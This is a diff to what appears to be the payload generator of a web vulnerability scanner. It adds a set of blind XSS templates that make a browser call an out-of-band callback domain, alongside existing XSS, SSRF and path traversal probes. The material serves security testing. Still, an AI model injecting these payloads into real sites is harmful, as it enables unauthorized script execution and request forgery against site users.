@@ -35,7 +35,7 @@ import re
 from collections import Counter
 from urllib.parse import quote
 
-CATEGORIES = ("xss", "ssrf", "path_traversal", "js_execution")
+CATEGORIES = ("xss", "js_execution", "blind_xss", "ssrf", "path_traversal")
 
 # 24 unique reflection tokens. Alphanumeric so they survive every
 # encoding unchanged and are unlikely to collide with real page content.
@@ -124,6 +124,47 @@ _JS_TEMPLATES = (
     "<script>alert(navigator.userAgent+'{m}')</script>",
 )
 
+# Blind XSS payloads: outbound callback triggers that execute without needing
+# reflection in the immediate response. If the payload is stored (comment,
+# profile, log) and rendered later in a browser context, the callback fires.
+# {cb} is substituted with the configured callback domain at scan time.
+_BLIND_XSS_TEMPLATES = (
+    "<script>fetch('http://{cb}/xss/{m}')</script>",
+    "<script>XMLHttpRequest().open('GET','http://{cb}/xss/{m}',true)</script>",
+    "<script>new Image().src='http://{cb}/xss/{m}'</script>",
+    "<script>new WebSocket('ws://{cb}/xss/{m}')</script>",
+    "<script>navigator.sendBeacon('http://{cb}/xss/{m}')</script>",
+    "<script>fetch('http://{cb}/xss/{m}',{{'method':'POST','body':'x'}})</script>",
+    "<script>document.createElement('img').src='http://{cb}/xss/{m}'</script>",
+    "<script>location='http://{cb}/xss/{m}'</script>",
+    "<script>top.location='http://{cb}/xss/{m}'</script>",
+    "<script>window.open('http://{cb}/xss/{m}')</script>",
+    "<script>setTimeout(()=>fetch('http://{cb}/xss/{m}'),0)</script>",
+    "<script>setInterval(()=>fetch('http://{cb}/xss/{m}'),1000)</script>",
+    "<svg onload=fetch('http://{cb}/xss/{m}')>",
+    "<img src=x onerror=fetch('http://{cb}/xss/{m}')>",
+    "<body onload=fetch('http://{cb}/xss/{m}')>",
+    "<iframe src=http://{cb}/xss/{m}>",
+    "<object data=http://{cb}/xss/{m}>",
+    "<embed src=http://{cb}/xss/{m}>",
+    "<a href=http://{cb}/xss/{m}>x</a>",
+    "<form action=http://{cb}/xss/{m}><input type=submit>",
+    "<script>import('http://{cb}/xss/{m}')</script>",
+    "<script>Function('return fetch(\"http://{cb}/xss/{m}\")')()</script>",
+    "<script>Promise.resolve().then(()=>fetch('http://{cb}/xss/{m}'))</script>",
+    "<script>requestAnimationFrame(()=>fetch('http://{cb}/xss/{m}'))</script>",
+    "<script>queueMicrotask(()=>fetch('http://{cb}/xss/{m}'))</script>",
+    "<svg><animate onbegin=fetch('http://{cb}/xss/{m}') attributeName=x>",
+    "<details open ontoggle=fetch('http://{cb}/xss/{m}')>",
+    "<video><source onerror=fetch('http://{cb}/xss/{m}')>",
+    "<audio src=x onerror=fetch('http://{cb}/xss/{m}')>",
+    "<input onfocus=fetch('http://{cb}/xss/{m}') autofocus>",
+    "<marquee onstart=fetch('http://{cb}/xss/{m}')>",
+    "<isindex action=http://{cb}/xss/{m} type=image>",
+    "<meta http-equiv=refresh content=0;url=http://{cb}/xss/{m}>",
+    "<base href=http://{cb}/xss/{m}>",
+)
+
 _SSRF_TEMPLATES = (
     "http://127.0.0.1/{m}",
     "http://localhost/{m}",
@@ -199,9 +240,10 @@ _TRAVERSAL_TEMPLATES = (
 
 _TEMPLATES = {
     "xss": _XSS_TEMPLATES,
+    "js_execution": _JS_TEMPLATES,
+    "blind_xss": _BLIND_XSS_TEMPLATES,
     "ssrf": _SSRF_TEMPLATES,
     "path_traversal": _TRAVERSAL_TEMPLATES,
-    "js_execution": _JS_TEMPLATES,
 }
 
 
@@ -263,12 +305,16 @@ def _apply_encoding(payload: str, enc: str) -> str:
 def _build() -> list:
     cases = []
     cid = 0
+    callback = "oast.callback.local"  # sentinel; engine substitutes real domain
     for cat in CATEGORIES:
         templates = _TEMPLATES[cat]
         for tmpl in templates:
             for enc in _ENCODINGS:
                 for marker in _MARKERS:
-                    raw = tmpl.format(m=marker)
+                    if "{cb}" in tmpl:
+                        raw = tmpl.format(m=marker, cb=callback)
+                    else:
+                        raw = tmpl.format(m=marker)
                     payload = _apply_encoding(raw, enc)
                     cid += 1
                     cases.append({
@@ -284,7 +330,7 @@ def _build() -> list:
                         "raw_payload": raw,
                         "marker": marker,
                         "description": (
-                            "Executable %s probe (%s encoding, token %s)."
+                            "Executable %s probe (%s encoding, token %s).."
                             % (cat, enc, marker)
                         ),
                     })
